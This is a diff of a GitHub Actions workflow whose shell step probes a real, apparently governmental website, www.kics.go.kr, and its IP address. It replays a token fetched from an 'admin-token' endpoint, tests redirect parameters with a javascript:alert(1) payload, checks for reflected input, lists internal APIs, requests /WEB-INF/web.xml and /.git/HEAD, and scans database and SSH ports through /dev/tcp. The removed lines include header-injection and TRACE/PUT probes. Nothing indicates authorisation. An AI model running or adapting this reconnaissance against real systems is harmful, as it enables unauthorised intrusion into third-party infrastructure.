@@ -6,21 +6,39 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: p1
+      - name: p2
         run: |
           set +e
           UA="Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
           B="https://www.kics.go.kr"
-          echo "### BODIES"
-          for p in "/pub-api/admin-token" "/pub-api/token-verify/PROBE123" "/pub-api/token-verify/" "/websquare/serverTime.wq?pattern=yyyyMMddHHmmssSSS" "/transkeyServlet?op=getInitTime" "/transkeyServlet?op=getToken" "/transkeyServlet?op=getKeyboardHash" "/portal/site/public2012/menuitem.8edb4a3446374da7119c3981ec2007a0?ReturnURL=//example.com" "/robots.txt" "/adchk"; do
-            echo "--- GET $p"; curl -sSL -m 25 -A "$UA" -k -w '\n[code=%{http_code} size=%{size_download}]\n' "$B$p" | head -c 700; echo
-          done
-          echo "### 3k4B reflection probes"
-          echo "--- 3k4B?Keyword=PROBE12345"; curl -sS -m 25 -A "$UA" -k -w '\n[%{http_code} %{size_download}]\n' "$B/3k4B?page=1&BoardID=1&Keyword=PROBE12345&cd=1&url=http://example.com&returnUrl=.." -o /tmp/a.out; grep -c "PROBE12345" /tmp/a.out
-          echo "--- HDR X-Forwarded-Host/X-Original-URL"; curl -sS -m 25 -A "$UA" -k -H "X-Forwarded-Host: evil.example.com" -H "X-Original-URL: /admin" -w '\n[%{http_code} %{size_download}]\n' -o /tmp/b.out "$B/"; grep -c "evil.example.com" /tmp/b.out
-          echo "--- OPTIONS /3k4B"; curl -sS -m 25 -A "$UA" -k -X OPTIONS -D - -o /dev/null "$B/3k4B" | head -12
-          echo "--- TRACE /"; curl -sS -m 25 -A "$UA" -k -X TRACE -w '\n[%{http_code}]\n' "$B/" | head -6
-          echo "--- PUT /3k4B"; curl -sS -m 25 -A "$UA" -k -X PUT -w '\n[%{http_code}]\n' -o /dev/null "$B/3k4B"
-          echo "--- Host override"; curl -sS -m 25 -A "$UA" -k -H "Host: www.kics.go.kr" -w '\n[%{http_code}]\n' -o /dev/null "https://116.67.124.65/"
-          echo "### headers /3k4B and /"; for p in "/3k4B" "/" "/adchk"; do echo "--- $p"; curl -sS -m 25 -A "$UA" -k -D - -o /dev/null "$B$p" | head -25; done
+          g(){ curl -sSL -m 25 -A "$UA" -k -w ' [code=%{http_code} sz=%{size_download}]\n' "$B$1" | head -c 400; echo; }
+          echo "### A token roundtrip"
+          T=$(curl -sS -m 25 -A "$UA" -k "$B/pub-api/admin-token" | sed -E 's/.*"data":"([^"]+)".*/\1/'); echo "issued=$T"
+          echo "verify_issued:"; g "/pub-api/token-verify/$T"
+          echo "verify_issued_again:"; g "/pub-api/token-verify/$T"
+          echo "verify_arbitrary:"; g "/pub-api/token-verify/TK_aaaaaaaaaaaaaaaaaaaaaaa"
+          echo "### B menu ReturnURL"
+          M="/portal/site/public2012/menuitem.8edb4a3446374da7119c3981ec2007a0"
+          echo "menu_no_rurl:"; g "$M"
+          echo "menu_rel:"; g "$M?ReturnURL=/portal/site/public2012/menuitem.5ddba09daebbada7119c3981ec2007a0"
+          echo "menu_proto_rel:"; g "$M?ReturnURL=example.com"
+          echo "menu_javascript:"; g "$M?ReturnURL=javascript:alert(1)"
+          echo "### C reflection"
+          echo "adchk_q:"; curl -sS -m 25 -A "$UA" -k "$B/adchk?Keyword=PROBEQ777&url=http://example.com&rurl=x" -o /tmp/c.out -w '[%{http_code} sz=%{size_download}] ' ; grep -o "PROBEQ777" /tmp/c.out | head -2; echo
+          echo "root_q:"; curl -sS -m 25 -A "$UA" -k "$B/?q=PROBEPATH999" -o /tmp/d.out -w '[%{http_code} sz=%{size_download}] '; grep -o "PROBEPATH999" /tmp/d.out | head -2; echo
+          echo "404body:"; cat /tmp/a.out 2>/dev/null; curl -sS -m 25 -A "$UA" -k "$B/nope-404-probe" ; echo
+          echo "### D api list"
+          for p in /api/code/getCodeInfo /api/code/getListCode /api/code/getListInstCd /api/menu/getMenuList /api/pp/yaa/yaae/ppaa0305/getListInstCtCd /api/pp/yab/yaba/ppaa040/getAlwEnfcYn /api/pp/yab/yabc/ppaa042/getCvlcpt /api/pp/myks/myksb/ppaa021/getPtlNtctCnt /api/code/getListTpsBankCd /api/code/getListInstCdUncvrTstng ; do printf "%-46s " "$p"; curl -sS -m 25 -A "$UA" -k "$B$p" | head -c 150 | tr '\n' ' '; echo; sleep 0.4; done
+          echo "### E misc"
+          g "/pub-api/UiEnviromentsInfo?x=1"
+          g "/WEB-INF/web.xml"
+          g "/.git/HEAD"
+          echo "### F tls"
+          echo | timeout 20 openssl s_client -connect www.kics.go.kr:443 -servername www.kics.go.kr -tls1_2 2>/dev/null | grep -E "Protocol|Cipher|subject=|issuer=|Verify return" | head -6
+          echo | timeout 20 openssl s_client -connect www.kics.go.kr:443 -servername www.kics.go.kr 2>/dev/null | openssl x509 -noout -enddate -issuer -subject 2>/dev/null
+          echo "### G ports"
+          for pt in 22 8080 8443 3306 1521 9200; do (timeout 6 bash -c "echo > /dev/tcp/116.67.124.65/$pt" 2>/dev/null && echo "port $pt OPEN" || echo "port $pt closed/filtered") ; done
+          echo "### H js 404 / bundle"
+          g "/cm/js/UiEnvironment.js"
+          g "/error.html"
           echo "### done"
